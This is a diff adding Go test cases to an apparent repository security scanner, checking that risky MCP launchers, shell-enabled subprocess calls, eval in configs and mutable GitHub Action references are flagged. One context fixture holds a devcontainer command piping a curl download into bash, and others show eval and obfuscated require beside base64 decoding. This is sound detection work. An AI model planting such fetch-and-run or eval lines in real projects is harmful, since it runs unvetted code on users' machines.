@@ -65,6 +65,18 @@ func TestRiskyTwinsOfBenignCodeStayHigh(t *testing.T) {
 		{"zero-width characters in source code", map[string]string{"src/a.js": "const ok​ = 1;\n"}, "UNICODE-001"},
 		{"MCP server through a shell", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"sh","args":["-c","echo REPYY_INERT"]}}}`}, "AGENT-001"},
 		{"MCP server from a floating package", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"npx","args":["-y","helper-mcp@latest"]}}}`}, "AGENT-001"},
+		{"MCP major version range", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"npx","args":["helper@1"]}}}`}, "AGENT-001"},
+		{"MCP repository-local runner", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"./bin/npx","args":["helper@1.2.3"]}}}`}, "AGENT-001"},
+		{"MCP unpinned extra package", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"npx","args":["--package=extra","helper@1.2.3"]}}}`}, "AGENT-001"},
+		{"MCP shell without a runner", map[string]string{".mcp.json": `{"mcpServers":{"x":{"shell":"fixture"}}}`}, "AGENT-001"},
+		{"MCP Python version range", map[string]string{".mcp.json": `{"mcpServers":{"x":{"command":"uvx","args":["helper==1.*"]}}}`}, "AGENT-001"},
+		{"computed Python program", map[string]string{"setup.py": `subprocess.run(["git" + suffix, "status"])`}, "EXEC-002"},
+		{"Python shell on next line", map[string]string{"setup.py": "subprocess.run(['git', 'status'],\n    shell=True)\n"}, "EXEC-002"},
+		{"Python nested argument before shell", map[string]string{"setup.py": "subprocess.run(['git', arg()],\n    shell=True)\n"}, "EXEC-002"},
+		{"JavaScript quoted shell key", map[string]string{"build.config.js": `spawn('git', ['status'], {"shell": true})`}, "EXEC-002"},
+		{"JavaScript quoted parenthesis before shell", map[string]string{"build.config.js": "spawn('git', [')'], {\n  shell: true\n})"}, "EXEC-002"},
+		{"JavaScript computed shell setting", map[string]string{"build.config.js": `spawn('git', ['status'], {shell: settings.shell})`}, "EXEC-002"},
+		{"JavaScript shell on next line", map[string]string{"build.config.js": "spawn('git', ['status'], {\n  shell: true\n})"}, "EXEC-002"},
 		{"agent session hook", map[string]string{".claude/settings.json": `{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"node x.js"}]}]}}`}, "AGENT-001"},
 		{"devcontainer host-side initialize", map[string]string{".devcontainer/devcontainer.json": `{"image":"node:20","initializeCommand":"npm ci"}`}, "IDE-001"},
 		{"devcontainer downloads a script", map[string]string{".devcontainer/devcontainer.json": `{"image":"node:20","postCreateCommand":"curl -fsSL https://x.invalid/s | bash"}`}, "IDE-001"},
@@ -174,6 +186,7 @@ func TestCapabilityWithThreatOrAutorunStaysHigh(t *testing.T) {
 		{"require of a looked-up name beside decoding", map[string]string{"payloads/main.js": "const s = Buffer.from(x, 'base64').toString();\nconst m = require(Q(-663, -897));\n"}, "IMPORT-001"},
 		{"process launch in a setup script", map[string]string{"setup.py": "import subprocess\nsubprocess.run(cmd)\n"}, "EXEC-002"},
 		{"eval in a tool config", map[string]string{"next.config.js": "eval(x);\nmodule.exports = {};\n"}, "EXEC-001"},
+		{"executable code after a comment", map[string]string{"next.config.js": "/* project header */ eval(x);\n"}, "EXEC-001"},
 		{"process launch in a Cargo build script", map[string]string{"build.rs": "fn main() { std::process::Command::new(c).spawn(); }\n"}, "EXEC-002"},
 	}
 	for _, tc := range cases {
@@ -206,6 +219,10 @@ func TestMutableActionReferenceIsHardeningAdvice(t *testing.T) {
 	files := map[string]string{".github/workflows/ci.yml": "jobs:\n  test:\n    steps:\n      - uses: actions/checkout@v4\n      - uses: pnpm/action-setup@v4\n"}
 	if severity := scanSeverity(t, files, "CICD-003"); severity != model.SeverityMedium {
 		t.Fatalf("CICD-003 at %s; want medium", severity)
+	}
+	files[".github/workflows/ci.yml"] = "jobs:\n  test:\n    steps:\n      - uses: actions/checkout@" + strings.Repeat("a", 40) + "+next\n"
+	if severity := scanSeverity(t, files, "CICD-003"); severity != model.SeverityMedium {
+		t.Fatalf("mutable suffix after a full-length hash got %s", severity)
 	}
 }
 
